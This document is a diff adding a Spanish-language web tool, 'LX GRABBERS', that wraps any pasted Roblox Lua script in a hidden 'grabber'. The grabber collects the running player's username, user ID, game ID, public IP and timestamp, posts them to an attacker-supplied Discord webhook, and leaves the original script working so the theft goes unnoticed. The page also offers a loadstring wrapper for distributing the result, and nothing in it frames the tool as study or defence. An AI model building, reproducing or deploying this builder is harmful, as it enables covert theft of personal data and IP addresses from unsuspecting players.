@@ -1,0 +1,316 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>LX GRABBERS - Convierte scripts en grabbers</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background: linear-gradient(135deg, #0a0e27 0%, #1a1f3a 100%);
+            font-family: monospace;
+            padding: 20px;
+        }
+        .container {
+            max-width: 1400px;
+            margin: 0 auto;
+        }
+        .header {
+            background: rgba(10,14,27,0.9);
+            border-radius: 20px;
+            padding: 25px;
+            margin-bottom: 25px;
+            text-align: center;
+            border: 2px solid #ff4444;
+        }
+        .lx-badge {
+            background: linear-gradient(135deg, #ff4444, #ff8888);
+            padding: 10px 25px;
+            border-radius: 50px;
+            font-weight: bold;
+            font-size: 2rem;
+            color: #0a0e27;
+            display: inline-block;
+        }
+        .subtitle {
+            color: #ff8888;
+            margin-top: 10px;
+        }
+        .main-grid {
+            display: grid;
+            grid-template-columns: 1fr 1fr;
+            gap: 25px;
+        }
+        .panel {
+            background: rgba(10,14,23,0.95);
+            border-radius: 20px;
+            padding: 20px;
+            border: 1px solid #ff4444;
+        }
+        .panel-title {
+            color: #ff4444;
+            font-size: 1.3rem;
+            margin-bottom: 15px;
+            border-bottom: 1px solid #ff4444;
+            padding-bottom: 10px;
+        }
+        textarea {
+            width: 100%;
+            height: 450px;
+            background: #070b14;
+            border: 1px solid #2a2f45;
+            border-radius: 12px;
+            padding: 15px;
+            color: #e0e5ff;
+            font-family: monospace;
+            font-size: 13px;
+            resize: vertical;
+        }
+        input {
+            width: 100%;
+            padding: 12px;
+            background: #070b14;
+            border: 1px solid #ff4444;
+            border-radius: 10px;
+            color: white;
+            font-family: monospace;
+            margin: 10px 0;
+        }
+        button {
+            background: #2a2f45;
+            border: 1px solid #ff4444;
+            color: white;
+            padding: 12px 24px;
+            border-radius: 10px;
+            cursor: pointer;
+            margin: 5px;
+            font-weight: bold;
+        }
+        button:hover {
+            background: #ff4444;
+            color: #0a0e27;
+        }
+        .btn-primary {
+            background: #ff4444;
+            color: #0a0e27;
+        }
+        .footer {
+            text-align: center;
+            padding: 20px;
+            color: #6c7293;
+            margin-top: 25px;
+        }
+        .toast {
+            position: fixed;
+            bottom: 20px;
+            right: 20px;
+            background: #ff4444;
+            color: #0a0e27;
+            padding: 12px 24px;
+            border-radius: 10px;
+            animation: fadeOut 2s ease forwards;
+            z-index: 1000;
+        }
+        @keyframes fadeOut {
+            0% { opacity: 1; }
+            100% { opacity: 0; visibility: hidden; }
+        }
+        .webhook-info {
+            background: #070b14;
+            border: 1px solid #ff4444;
+            border-radius: 10px;
+            padding: 15px;
+            margin-top: 15px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="header">
+            <div>
+                <span class="lx-badge">LX GRABBERS</span>
+                <p class="subtitle">🎣 Convierte cualquier script en grabber + webhook</p>
+            </div>
+        </div>
+
+        <div class="main-grid">
+            <div class="panel">
+                <div class="panel-title">📝 Script Original</div>
+                <textarea id="inputCode" placeholder="Pega tu script aquí..."></textarea>
+                <input type="text" id="webhookUrl" placeholder="URL de tu Webhook de Discord">
+                <div class="webhook-info">
+                    <small style="color:#ff8888;">📌 El webhook recibirá:</small>
+                    <small style="color:#8b93b0;">· IP del usuario</small>
+                    <small style="color:#8b93b0;">· Nombre de usuario de Roblox</small>
+                    <small style="color:#8b93b0;">· ID del juego</small>
+                    <small style="color:#8b93b0;">· Fecha y hora</small>
+                </div>
+                <button class="btn-primary" onclick="convertirGrabber()">🎣 Convertir a Grabber</button>
+                <button onclick="clearInput()">🗑️ Limpiar</button>
+                <button onclick="loadExample()">📋 Ejemplo</button>
+            </div>
+
+            <div class="panel">
+                <div class="panel-title">🔒 Script Grabber Generado</div>
+                <textarea id="outputCode" readonly placeholder="El script grabber aparecerá aquí..."></textarea>
+                <button onclick="copyOutput()">📋 Copiar Grabber</button>
+                <button onclick="copyComando()">📋 Copiar loadstring</button>
+            </div>
+        </div>
+
+        <div class="footer">
+            <p>LX GRABBERS - El script original se mantiene intacto, solo se AGREGAR la función grabber</p>
+        </div>
+    </div>
+
+    <script>
+        const inputCode = document.getElementById('inputCode');
+        const outputCode = document.getElementById('outputCode');
+        const webhookUrl = document.getElementById('webhookUrl');
+
+        function convertirGrabber() {
+            let scriptOriginal = inputCode.value;
+            let webhook = webhookUrl.value;
+            
+            if (scriptOriginal.trim() === '') {
+                showToast('❌ Pega un script primero');
+                return;
+            }
+            
+            if (webhook.trim() === '') {
+                showToast('❌ Pon la URL de tu webhook de Discord');
+                return;
+            }
+
+            // Código grabber que se agregará al script
+            let grabberCode = `
+--[[ LX GRABBER v1.0 - Datos del usuario ]]
+local function enviarWebhook(datos)
+    local url = "${webhook}"
+    local data = {
+        content = datos,
+        username = "LX Grabber",
+        avatar_url = "https://i.imgur.com/4M34hi2.png"
+    }
+    local json = game:GetService("HttpService"):JSONEncode(data)
+    local headers = {["Content-Type"] = "application/json"}
+    local request = syn and syn.request or http_request or fluxus and fluxus.request or request or http.request
+    if request then
+        request({
+            Url = url,
+            Method = "POST",
+            Headers = headers,
+            Body = json
+        })
+    end
+end
+
+-- Obtener datos del usuario
+local user = game.Players.LocalPlayer
+local userName = user.Name
+local userId = user.UserId
+local gameId = game.PlaceId
+local gameName = game.Name
+local ip = "No se pudo obtener" 
+local fecha = os.date("%Y-%m-%d %H:%M:%S")
+
+-- Intentar obtener IP
+pcall(function()
+    local http = game:GetService("HttpService")
+    local response = http:GetAsync("https://api.ipify.org")
+    ip = response
+end)
+
+-- Crear mensaje para webhook
+local mensaje = string.format([[
+**🎣 LX GRABBER DETECTADO**
+━━━━━━━━━━━━━━━━━━━━
+**👤 Usuario:** %s
+**🆔 ID:** %s
+**🎮 Juego:** %s (ID: %s)
+**🌐 IP:** %s
+**📅 Fecha:** %s
+━━━━━━━━━━━━━━━━━━━━
+**✅ Script ejecutado correctamente**
+]], userName, userId, gameName, gameId, ip, fecha)
+
+-- Enviar webhook
+enviarWebhook(mensaje)
+print("[[LX GRABBER]] Datos enviados al webhook")
+
+-- Script original
+${scriptOriginal}
+`;
+
+            outputCode.value = grabberCode;
+            showToast('✅ Script convertido a grabber correctamente');
+        }
+
+        function copyOutput() {
+            if (outputCode.value === '') {
+                showToast('❌ No hay grabber generado');
+                return;
+            }
+            outputCode.select();
+            document.execCommand('copy');
+            showToast('📋 Grabber copiado');
+        }
+
+        function copyComando() {
+            if (outputCode.value === '') {
+                showToast('❌ Genera un grabber primero');
+                return;
+            }
+            
+            // Generar comando loadstring con el grabber
+            let comando = `loadstring([[\n${outputCode.value}\n]])()`;
+            navigator.clipboard.writeText(comando);
+            showToast('📋 loadstring copiado');
+        }
+
+        function clearInput() {
+            inputCode.value = '';
+            webhookUrl.value = '';
+            outputCode.value = '';
+            showToast('🗑️ Todo limpiado');
+        }
+
+        function loadExample() {
+            inputCode.value = `-- Script de ejemplo
+local player = game.Players.LocalPlayer
+local gui = Instance.new("ScreenGui")
+gui.Parent = player:WaitForChild("PlayerGui")
+
+local frame = Instance.new("Frame")
+frame.Size = UDim2.new(0, 300, 0, 200)
+frame.Position = UDim2.new(0.5, -150, 0.5, -100)
+frame.BackgroundColor3 = Color3.fromRGB(30, 30, 40)
+frame.Parent = gui
+
+local button = Instance.new("TextButton")
+button.Size = UDim2.new(0, 100, 0, 40)
+button.Position = UDim2.new(0.5, -50, 0.8, 0)
+button.Text = "Ejecutar"
+button.Parent = frame
+
+button.MouseButton1Click:Connect(function()
+    print("Botón presionado")
+end)`;
+            webhookUrl.value = "https://discord.com/api/webhooks/ID/TOKEN";
+            showToast('📝 Ejemplo cargado (cambia el webhook)');
+        }
+
+        function showToast(msg) {
+            let toast = document.createElement('div');
+            toast.className = 'toast';
+            toast.textContent = msg;
+            document.body.appendChild(toast);
+            setTimeout(() => toast.remove(), 2000);
+        }
+    </script>
+</body>
+                  </html>
